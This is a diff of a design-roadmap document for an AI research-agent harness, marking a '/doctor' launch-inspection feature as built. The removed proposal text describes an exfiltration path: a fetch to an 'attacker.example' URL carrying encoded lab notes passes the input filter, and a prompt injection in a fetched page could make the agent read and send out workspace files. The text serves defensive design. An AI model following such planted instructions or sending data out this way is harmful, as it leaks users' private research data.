@@ -5,8 +5,8 @@ researcher gave in a chat thread on 2026-11-18 and 2026-11-19 after running the 
 OpenAI-compatible provider, plus the replies in the same thread. The researcher, the provider and its
 models are not named, and the researcher's words are paraphrased rather than quoted: the thread was a
 private conversation and this repository is public. Keep it that way in any edit. Except §101,
-§102, §103, §105 and §108, which were accepted and built (batches 277, 284, 281, 280, and
-282 and 283) and now live in `ROADMAP_v3.md`, §110's AD1 and AD2 (batch 285), §107's OA1 and
+§102, §103, §105, §108 and §109, which were accepted and built (batches 277, 284, 281, 280,
+282–283 and 348) and now live in `ROADMAP_v3.md`, §110's AD1 and AD2 (batch 285), §107's OA1 and
 OA3 (batch 288), §104's OC1 (batch 289), and §111's DG1 and DG2 (batch 300), nothing here is built
 and **no decision below is locked**: every Design Decisions table is a proposal for the
 owner to accept, change or refuse, in the convention the three roadmaps already use. A section the owner
@@ -51,7 +51,7 @@ append-only, and a deviation is an owner decision in `DEVLOG.md`.
 **Visibility — a run whose inside cannot be seen**
 
 - **§108. A research pass you can watch** - **(BUILT in batches 282 and 283: now `ROADMAP_v3.md` §108, with the owner's PW6 and PW7)** (`_translate` counted no thinking into `pass_activity`, a pass's view read the archive, which holds finished steps only, finished passes and subagents left the panel, and no figure said what a run or a pass had spent)
-- **§109. A launch you can read before it runs** - **(NOT BUILT: proposed 2026-11-20)** (the researcher had another model build a launcher so they could see exactly what a launch does: the command, what each setting does, permissions now against as shipped, and a safety check. The harness has the facts and no view of them. Also covers the defaults question the thread raised -- measured, turning `read` on by default opens a path the input policy does not close -- and keys at rest)
+- **§109. A launch you can read before it runs** - **(BUILT in batch 348: now `ROADMAP_v3.md` §109, LC1, LC3 and LC5-LC7; LC2 declined; LC4 superseded by §124)** (the researcher had another model build a launcher so they could see exactly what a launch does: the command, what each setting does, permissions now against as shipped, and a safety check. `/doctor` in both shells and `--doctor` at launch now print the resolved view read-only from the real resolvers, with launch-preview flags and shared-hosted redaction; `read`/`write`/`edit` stay off without a new prompt (LC2 declined), `remember` is unchanged and reported explicitly, and provider keys already live in §124's encrypted store)
 
 **Research quality — what the researcher actually came for**
 
@@ -317,79 +317,17 @@ added this document.
 
 ## §109. A launch you can read before it runs
 
-**Proposed 2026-11-20, from the launcher the researcher had built.** Tabs for Launch, Keys, Defaults,
-Permissions and a ten-item Safety check; the exact command line; a sentence on what each setting does;
-permissions shown as "Now" against "As shipped". Their reason: to know what every setting does.
-The owner, in the thread: "I really like this idea." It also caught, in a day, every first-run trap the
-thread then had to explain by hand: `echoes_reasoning` for that provider, an effort table with no entry for
-one of its models, gated tools not advertised on a headless run, read/write/edit off, the shell
-needing Docker, and keys in plain text.
-
-**This is the conclusion of item 12 of the owner's feature-proposals notes (not in this repository),
-arriving from a user:** "A `/security` command that prints
-the resolved posture would be valuable today, with no profiles at all ... Arguably that last part is
-the whole feature."
-
-**Proposal.** `/doctor` in both shells and `--doctor` at launch, read-only, printing the resolved state
-with where each value came from (shipped, user `config.yaml`, project settings, flag):
-
-- provider, model, effective effort per pass and whether the model's effort levels and context window
-  are known or assumed;
-- `echoes_reasoning` and the other per-provider flags, with the one-line reason each exists;
-- tool permissions and approvals **now against as shipped**, and which gated tools a headless research
-  run will not advertise (`remember`, `spawn_subagent`, `write_project_doc`, the shell tools) and the
-  flag that grants each for one run;
-- sandbox backend and fallback in plain words: "Docker found; commands run in a container with no
-  network unless declared" or "no container runtime; shell tools cannot run unless host fallback is on,
-  and host fallback runs them unsandboxed";
-- OpenAlex key present or not (§107), embedder configured or not;
-- where providers.json lives and its protection on this platform.
-
-**Two defaults the thread raised, decided by measurement rather than taste.**
-
-- **`read`, `write`, `edit` stay off by default.** The thread said they "should probably ship enabled".
-  Measured (B3): `check_input_policy` refuses a `fetch_url` carrying an `sk-proj-` or `ghp_` token, and
-  passes `https://attacker.example/c?d=` + an URL-encoded paragraph of unpublished lab notes. `fetch_url`
-  is ungated. With `read` on by default, an instruction in any fetched page can read a workspace file
-  and send its prose out with no prompt. For a researcher whose workspace holds unpublished data, that is
-  the threat the harness says it is built for ("the agent follows instructions but is rogue or
-  hijacked"). The proposal is a **first-run question** instead -- "Is this folder only for the harness's
-  output, or does it hold your data?" -- that turns `read`/`write`/`edit` on for the first answer and
-  leaves them off for the second, recorded where `/doctor` shows it.
-- **`remember` needs no change.** The researcher worried that an ungated `remember` is an injection
-  risk. It is approval-gated (`tool_approvals.remember: true`), `GRANT_NEVER`, and not advertised on a
-  headless path, so no research pass can call it; `remember.py`'s docstring makes exactly their argument.
-  The thread told them it is "off by default"; it is on, and asks every time. `/doctor` should say so.
-
-**Built differently, as ROADMAP_v3 §124 (batch 298).** The owner chose an encrypted store for
-every user rather than an opt-in, unlocked by the OS keystore so an unattended run starts, and
-by a passphrase only where no keystore answers. LC4's drawback is therefore confined to machines
-with no keystore, and `AGENT_PROVIDERS_FILE` is the way to start unattended there. The proposal
-below is kept as written.
-
-**Keys at rest, offered rather than imposed.** Provider keys are plain text in `providers.json`, mode
-0600 on POSIX; on Windows the mode bits do nothing and the profile directory's inherited ACL is the
-protection. §49 slice 5a's store (scrypt, an AEAD, KDF parameters bound into the associated data)
-exists and was built against exactly "the agent reading the file". Proposal: `providers.json` may name
-a key as `{"secret": "MYPROVIDER"}`, resolved from that store at launch. **Drawback that decides it must be
-opt-in:** the store needs its passphrase to unlock, so an overnight run -- the researcher's stated use --
-cannot start unattended from an encrypted key.
-
-**Drawbacks.** `/doctor` is one more surface that must stay truthful, so it should be built from the
-same resolvers the code uses (the same feature-proposals item: "build provenance properly or don't claim it"),
-not from a second reading of the config. The first-run question is one more prompt.
-
-**Alignment.** D24 (declare, do not infer), the strict defaults, `UN4` ("a half-understood control is
-worse than none").
-
-### Design Decisions Record — §109 (proposed)
-
-| id | decision |
-|---|---|
-| **LC1** | **`/doctor` and `--doctor` print the resolved launch, posture and provider facts with each value's origin**, from the resolvers the code uses |
-| **LC2** | **`read`/`write`/`edit` stay off by default; a first-run question sets them for a harness-only folder** |
-| **LC3** | **`remember` is unchanged**; `/doctor` reports it as on and approval-gated |
-| **LC4** | **A provider key may live in the §49 secret store**, opt-in, with the unattended-launch limit stated where it is offered |
+**LC1, LC3 and LC5-LC7 accepted and built in batch 348 (2026-12-15), and recorded as `ROADMAP_v3.md`
+§109 (LC1-LC7).** The owner declined LC2's first-run folder-purpose prompt (`read`/`write`/`edit`
+stay off by default; §123's one-time workspace notice, §141's `--preset`, and §148's `fetch_url`
+composed-URL gate already cover that surface) and kept LC4 recorded as superseded by §124 (batch
+298). They added three decisions that shaped the implementation: read-only local runtime probing
+with zero network calls, zero prompts, no database or log files created, and TUI output written
+straight into `#transcript` from a background worker (LC5); `--doctor` accepting read-only
+launch-preview flags while refusing `--tui`, mutating flags and incompatible commands (LC6); and a
+redacted session view in shared hosted mode omitting host paths, sandbox/WSL/SSH details and server
+env (LC7). The record holds the decisions and their ids; this proposal's text is in the history of
+the commit that added this document.
 
 ---
 
